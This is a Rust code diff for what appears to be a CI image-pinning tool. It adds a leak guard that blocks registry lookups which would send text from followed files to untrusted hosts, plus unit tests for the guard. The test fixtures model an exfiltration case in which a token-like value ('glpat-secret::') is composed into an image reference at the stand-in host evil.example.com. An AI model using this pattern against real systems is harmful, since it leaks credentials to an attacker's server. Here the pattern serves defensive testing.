@@ -19,7 +19,7 @@ use crate::report::{Notice, ReasonClass, Skip, Status};
 use crate::run::Ctx;
 
 use super::decide::{decide_use, where_of};
-use super::{Planned, UseState, recorded_tag};
+use super::{Planned, UseState, guard, recorded_tag};
 
 /// The reason of a context-file use whose held pin is stale (D437).
 pub(super) const IN_CONTEXT: &str = "in a context file";
@@ -87,7 +87,9 @@ pub(super) fn kept_row(kept: &Kept, why: &str) -> Skip {
 /// kept: in a context file)`; an `unresolved` plan gives its own row
 /// (D440). A use whose record equals its composed tag
 /// costs no request and gets no row (a moved tag there stays unchecked,
-/// as every pin in a context file).
+/// as every pin in a context file). D501: the lookup obeys the leak
+/// guard ([`guard::may_look_up`]): none for a use in a followed file, and
+/// one for a value holding followed text only where it may be sent.
 pub(super) async fn context_rows<P: Plugin>(
     p: &P,
     ctx: &Ctx,
@@ -106,10 +108,13 @@ pub(super) async fn context_rows<P: Plugin>(
         let (x, d) = parsed.get(i)?.as_ref().zip(s.decision.as_ref())?;
         let (recorded, _) = recorded_tag(u, files, p.recorded_on_line(x))?;
         let differs = p.reads_record(u, x) && p.record_differs(u, x, recorded);
-        differs.then_some((u, x, d, recorded, file))
+        differs.then_some((u, x, d, recorded, file, s.location.as_ref()))
     });
     let futures: Vec<_> = candidates
-        .map(|(u, x, d, recorded, file)| async move {
+        .map(|(u, x, d, recorded, file, loc)| async move {
+            if !guard::may_look_up(ctx, u, loc).await {
+                return None; // D501: no request, no row
+            }
             let _permit = sem.acquire().await.expect("semaphore is never closed");
             let plan = p.resolve_use(ctx, u, x, d, Some(recorded)).await;
             context_row(u, file, &kept(u, plan)?)
@@ -164,7 +169,8 @@ pub(super) struct FailedStale {
 /// the held digest makes its row `unresolved (stale pin <12> kept:
 /// <reason>)` in a run file and D437's in a context file; an `unresolved`
 /// plan gives its own row (D440). Dropped uses
-/// and an exceeded model are left alone. Each candidate's value is lent
+/// and an exceeded model are left alone; the lookup obeys the leak guard
+/// as in [`context_rows`] (D501). Each candidate's value is lent
 /// its `as_seen` for the check and restored before returning.
 pub(super) async fn failed<P: Plugin>(
     p: &P,
@@ -208,6 +214,9 @@ pub(super) async fn failed<P: Plugin>(
                 .decision
                 .as_ref()
                 .filter(|_| state.seen.off.is_none())?;
+            if !guard::may_look_up(ctx, u, state.location.as_ref()).await {
+                return None; // D501: the use keeps its failure row
+            }
             let _permit = sem.acquire().await.expect("semaphore is never closed");
             let plan = p.resolve_use(ctx, u, &x, d, Some(recorded)).await;
             Some((i, kept(u, plan)?))
@@ -228,4 +237,240 @@ pub(super) async fn failed<P: Plugin>(
         project.uses[i].value = Err(f);
     }
     out
+}
+
+#[cfg(test)]
+mod tests {
+    use super::super::fake::{FakeModel, FakeParsed, FakeTarget, Model, sel, var};
+    use super::super::guard::support::{VARS, ctx, site_in, sub, with_followed};
+    use super::super::{UseState, decide};
+    use super::*;
+    use crate::files::MemFiles;
+    use crate::origin::{FileId, TextEdit};
+    use crate::plugin::{KindSpec, PluginMeta, ScanError, Source};
+    use crate::policy::Location;
+    use std::path::Path;
+    use std::sync::atomic::Ordering;
+
+    /// [`FakeModel`] whose every use records a tag its value no longer
+    /// composes (D437, D438 candidates).
+    struct Stale(FakeModel);
+
+    impl PluginMeta for Stale {
+        fn id(&self) -> &'static str {
+            self.0.id()
+        }
+        fn kinds(&self) -> &'static [KindSpec] {
+            self.0.kinds()
+        }
+    }
+
+    impl Plugin for Stale {
+        type Target = FakeTarget;
+        type Parsed = FakeParsed;
+        fn scan(
+            &self,
+            path: &Path,
+            text: &str,
+            on: &crate::plugin::KindSet,
+        ) -> Result<Vec<FakeTarget>, ScanError> {
+            self.0.scan(path, text, on)
+        }
+        async fn resolve(&self, ctx: &Ctx, src: &Source<'_>, t: &FakeTarget) -> Finding {
+            self.0.resolve(ctx, src, t).await
+        }
+        fn parse_use(
+            &self,
+            u: &Use<FakeTarget>,
+            text: &str,
+            env: &ProjectEnv,
+        ) -> Result<FakeParsed, Skip> {
+            self.0.parse_use(u, text, env)
+        }
+        fn location(&self, p: &FakeParsed) -> Option<Location> {
+            self.0.location(p)
+        }
+        fn record_differs(&self, _: &Use<FakeTarget>, _: &FakeParsed, _: &str) -> bool {
+            true
+        }
+        async fn resolve_use(
+            &self,
+            ctx: &Ctx,
+            u: &Use<FakeTarget>,
+            p: &FakeParsed,
+            d: &crate::policy::Decision,
+            recorded: Option<&str>,
+        ) -> Plan {
+            self.0.resolve_use(ctx, u, p, d, recorded).await
+        }
+    }
+
+    const D: &str = "sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa";
+    const NEW: &str = "sha256:bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb";
+
+    /// A re-pin of use 0 of `project` (its held digest replaced).
+    fn repin(project: &Project<FakeTarget>) -> Plan {
+        let c = match &project.uses[0].value {
+            Ok(c) => c.clone(),
+            Err(f) => f.as_seen.clone().expect("a value as seen"),
+        };
+        let at = c.text().find("sha256:").expect("a held digest");
+        let edit = TextEdit {
+            range: at..at + D.len(),
+            with: NEW.to_string(),
+        };
+        Plan {
+            edits: vec![edit],
+            ..Plan::new(Status::Pinned)
+        }
+    }
+
+    /// `exfil-stale`'s context file: `image: evil.example.com/x:$T@<d>  # 1`.
+    fn ctx_file() -> MemFiles {
+        let text = format!("j:\n  image: evil.example.com/x:$T@{D}  # 1\n");
+        MemFiles::new()
+            .run("ci.yml", "j:\n  image: a:1\n")
+            .repo("ctx.yml", &text)
+    }
+
+    /// One use at `ctx.yml` (`rel`) composed as `evil.example.com/x:` + `$T`
+    /// (followed, from `ext`, unless `None`: then `1`) + `@<d>`.
+    fn stale_use(files: &dyn ProjectFiles, rel: &str, ext: Option<FileId>) -> Project<FakeTarget> {
+        let mut m = Model::over(files);
+        let at = m.site(rel, &format!("evil.example.com/x:$T@{D}"));
+        let t = match ext {
+            Some(ext) => {
+                let def_at = site_in(files, ext, "\"glpat-secret::\"");
+                let lit = m.lit(&def_at);
+                var(m.def("T", def_at, "global"), vec![lit])
+            }
+            None => Part::Computed {
+                name: "T".into(),
+                value: "1".into(),
+            },
+        };
+        let tail = format!("@{D}");
+        let parts = vec![sub(&at, 0, "evil.example.com/x:"), t, sub(&at, 21, &tail)];
+        m.use_ok("image", at, "j", parts);
+        m.build()
+    }
+
+    /// D437 over `project`: the rows and the lookups made.
+    async fn context(
+        project: &Project<FakeTarget>,
+        ctx: &Ctx,
+        files: &dyn ProjectFiles,
+    ) -> (Vec<(String, Planned)>, usize) {
+        let plugin = Stale(FakeModel::new(vec![]).plan(0, repin(project)));
+        let (env, sel) = (ProjectEnv::default(), sel());
+        let (states, parsed) = decide::uses(&plugin, ctx, project, &env, &sel, files).await;
+        let sem = Semaphore::new(4);
+        let rows = context_rows(&plugin, ctx, project, &states, &parsed, files, &sem).await;
+        (rows, plugin.0.calls.resolve_use.load(Ordering::SeqCst))
+    }
+
+    use crate::origin::Part;
+
+    /// D501 (a): a use sited in a followed file gets no lookup and no row,
+    /// even for a trusted host.
+    #[tokio::test]
+    async fn stale_context_followed_site_no_lookup() {
+        let base = MemFiles::new().run("ci.yml", "j:\n  image: a:1\n");
+        let text = format!("{VARS}k:\n  image: evil.example.com/z:1@{D}  # 2\n");
+        let (files, ext) = with_followed(&base, &text);
+        let mut m = Model::over(&files);
+        let at = site_in(&files, ext, &format!("evil.example.com/z:1@{D}"));
+        let lit = m.lit(&at);
+        m.use_ok("image", at, "k", vec![lit]);
+        let project = m.build();
+        let ctx = ctx(&["evil.example.com"], &[], true);
+        let (rows, lookups) = context(&project, &ctx, &files).await;
+        assert_eq!((rows.len(), lookups), (0, 0));
+        assert!(ctx.followed_sent().is_empty());
+    }
+
+    /// D501 (b), S12: a context-file use holding followed text is not
+    /// looked up for an untrusted host: no request, no row (D437).
+    #[tokio::test]
+    async fn stale_context_followed_text_untrusted_no_lookup() {
+        let base = ctx_file();
+        let (files, ext) = with_followed(&base, VARS);
+        let project = stale_use(&files, "ctx.yml", Some(ext));
+        let ctx = ctx(&[], &[], false);
+        let (rows, lookups) = context(&project, &ctx, &files).await;
+        assert_eq!((rows.len(), lookups), (0, 0));
+    }
+
+    /// D501 (b), S12: a failed use holding followed text (D438) is not
+    /// looked up for an untrusted host: it keeps its failure row.
+    #[tokio::test]
+    async fn stale_failed_followed_text_untrusted_no_lookup() {
+        let text = format!("j:\n  image: evil.example.com/x:$T@{D}  # 1\n");
+        let base = MemFiles::new().run("ci.yml", &text);
+        let (files, ext) = with_followed(&base, VARS);
+        let mut project = stale_use(&files, "ci.yml", Some(ext));
+        let plan = repin(&project);
+        let Ok(c) = project.uses[0].value.clone() else {
+            unreachable!()
+        };
+        let reason = Skip::new(ReasonClass::Policy, "the edit site escapes");
+        project.uses[0].value = Err(Failed {
+            reason,
+            defs: c.defs(),
+            as_seen: Some(c),
+        });
+        let plugin = Stale(FakeModel::new(vec![]).plan(0, plan));
+        let ctx = ctx(&[], &[], false);
+        let states = vec![UseState::default()];
+        let sem = Semaphore::new(4);
+        let env = ProjectEnv::default();
+        let out = failed(&plugin, &ctx, &mut project, &states, &env, &files, &sem).await;
+        assert!(out.run.is_empty() && out.context.is_empty());
+        assert_eq!(plugin.0.calls.resolve_use.load(Ordering::SeqCst), 0);
+        assert!(project.uses[0].value.is_err());
+    }
+
+    /// Row 62 (D501): a trusted destination is looked up as BA; nothing
+    /// recorded.
+    #[tokio::test]
+    async fn stale_followed_text_trusted_looks_up() {
+        let base = ctx_file();
+        let (files, ext) = with_followed(&base, VARS);
+        let project = stale_use(&files, "ctx.yml", Some(ext));
+        let ctx = ctx(&["evil.example.com"], &[], false);
+        let (rows, lookups) = context(&project, &ctx, &files).await;
+        assert_eq!((rows.len(), lookups), (1, 1));
+        assert!(ctx.followed_sent().is_empty());
+    }
+
+    /// D501, D448: under `send-followed-text` the untrusted host is looked
+    /// up and recorded for L5.
+    #[tokio::test]
+    async fn stale_followed_text_opt_in_records_host() {
+        let base = ctx_file();
+        let (files, ext) = with_followed(&base, VARS);
+        let project = stale_use(&files, "ctx.yml", Some(ext));
+        let ctx = ctx(&[], &[], true);
+        let (rows, lookups) = context(&project, &ctx, &files).await;
+        assert_eq!((rows.len(), lookups), (1, 1));
+        assert_eq!(ctx.followed_sent(), ["evil.example.com"]);
+    }
+
+    /// guard: a context-file use of run text keeps BA's lookup and row
+    /// (an untrusted host, nothing recorded).
+    #[tokio::test]
+    async fn stale_run_text_unchanged() {
+        let base = ctx_file();
+        let (files, _) = with_followed(&base, VARS);
+        let project = stale_use(&files, "ctx.yml", None);
+        let ctx = ctx(&[], &[], false);
+        let (rows, lookups) = context(&project, &ctx, &files).await;
+        assert_eq!((rows.len(), lookups), (1, 1));
+        let f = &rows[0].1.finding;
+        assert_eq!(
+            (rows[0].0.as_str(), f.status),
+            ("ctx.yml", Status::Unresolved)
+        );
+        assert!(ctx.followed_sent().is_empty());
+    }
 }
